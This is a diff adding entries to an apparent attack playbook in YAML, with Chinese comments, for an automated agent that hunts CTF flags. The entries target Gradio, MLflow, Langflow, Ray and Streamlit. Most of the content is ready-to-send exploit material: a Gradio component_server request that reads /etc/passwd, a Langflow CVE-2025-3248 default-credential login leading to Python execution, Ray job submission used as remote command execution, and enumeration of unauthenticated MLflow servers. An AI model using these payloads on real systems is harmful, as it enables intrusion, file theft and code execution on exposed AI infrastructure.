@@ -1594,3 +1594,78 @@ cves:
     attack: "SPA/前端 bundle 里常硬编码 access key、内部 API 地址与测试账号：先 grep 一遍 *.js 再决定要不要打后端。"
     payloads: []
     confidence: 0.3
+
+  # ---- 第八十一轮审计：AI/数据组件族（c-05 Gradio 7860 等）----
+  # templates: 字段 = nuclei 模板库相对路径（镜像里 /opt/agent/nuclei-templates/
+  # 下真实存在），cve_match 命中时随条目一起给出——组件型条目没有
+  # http/cves/<year>/ 路径，模板直达靠它。
+
+  - cve: GRADIO-COMPONENT-LFI
+    product: gradio
+    severity: high
+    patterns: ["gradio", "__gradio", "gradio_mode", "gradio-app"]
+    attack: "Gradio 3.x component_server 任意方法文件读（horizon3 披露，3.47/3.50.2 系）：POST /component_server {\"component_id\":\"0\",\"data\":\"/etc/passwd\",\"fn_name\":\"make_temp_copy_if_needed\"} → 回 /file=<path> 再 GET。SSRF 走 image/download 组件。默认端口 7860；先 GET / 看 __gradio_mode__ 特征，再 lfi_probe 兜底。"
+    payloads:
+      - method: POST
+        path: /component_server
+        headers:
+          Content-Type: application/json
+        data: "{\"component_id\": \"0\", \"data\": \"/etc/passwd\", \"fn_name\": \"make_temp_copy_if_needed\", \"session_hash\": \"aaaaaaaaaaa\"}"
+    templates:
+      - http/vulnerabilities/gradio/gradio-lfi.yaml
+      - http/vulnerabilities/gradio/gradio-ssrf.yaml
+      - http/technologies/gradio-detect.yaml
+    confidence: 0.8
+
+  - cve: MLFLOW-UNAUTH
+    product: mlflow
+    severity: high
+    patterns: ["mlflow"]
+    attack: "MLflow tracking server 默认无鉴权：/ajax-api/2.0/mlflow/experiments/search 枚举实验、/model-versions/get 看模型；artifact 存储常可穿越读盘上任意文件（artifact_uri 指哪读哪）。旗常藏在 run 的 artifact/metrics/备注里——先枚举再逐个翻。"
+    payloads:
+      - method: GET
+        path: /ajax-api/2.0/mlflow/experiments/search
+    templates:
+      - http/exposed-panels/mlflow-panel.yaml
+      - http/misconfiguration/mlflow-unauth.yaml
+    confidence: 0.75
+
+  - cve: CVE-2025-3248
+    product: langflow
+    severity: critical
+    patterns: ["langflow"]
+    attack: "Langflow <=1.2 预认证 RCE（CVE-2025-3248）：POST /api/v1/login（常配 langflow/langflow 或空口令）+ /api/v1/validate/code 直接执行 Python；flow 导入接口亦曾可求值。先判版本（/api/v1/version 类端点），validate/code 是最短路径。"
+    payloads:
+      - method: POST
+        path: /api/v1/login
+        headers:
+          Content-Type: application/json
+        data: "{\"username\": \"langflow\", \"password\": \"langflow\", \"type\": \"user\"}"
+    templates:
+      - http/technologies/langflow-detect.yaml
+      - http/exposures/apis/langflow-api-exposure.yaml
+    confidence: 0.85
+
+  - cve: RAY-DASHBOARD-UNAUTH
+    product: ray
+    severity: high
+    patterns: ["ray dashboard", "ray-dashboard", "x-ray-version"]
+    attack: "Ray Dashboard 无鉴权（默认 :8265）：/api/version 判存在、/nodes?view=summary 摸节点、POST /api/jobs/ 提交 shell 命令 = RCE；state API /api/state 亦常开。旗多在 job 输出或 head 节点环境变量里。"
+    payloads:
+      - method: GET
+        path: /api/version
+    templates:
+      - http/misconfiguration/ray-dashboard.yaml
+    confidence: 0.7
+
+  - cve: STREAMLIT-DETECT
+    product: streamlit
+    severity: medium
+    patterns: ["streamlit", "_stcore"]
+    attack: "Streamlit 应用基本是 UI 壳：旗藏在应用代码/配置或表单背后。看 /healthz、static/ 资产、页面源码里的 widget 值与 _stcore 配置；带文件参数的页面配 lfi_probe，表单页配 web_forms。"
+    payloads:
+      - method: GET
+        path: /healthz
+    templates:
+      - http/technologies/streamlit-detect.yaml
+    confidence: 0.6
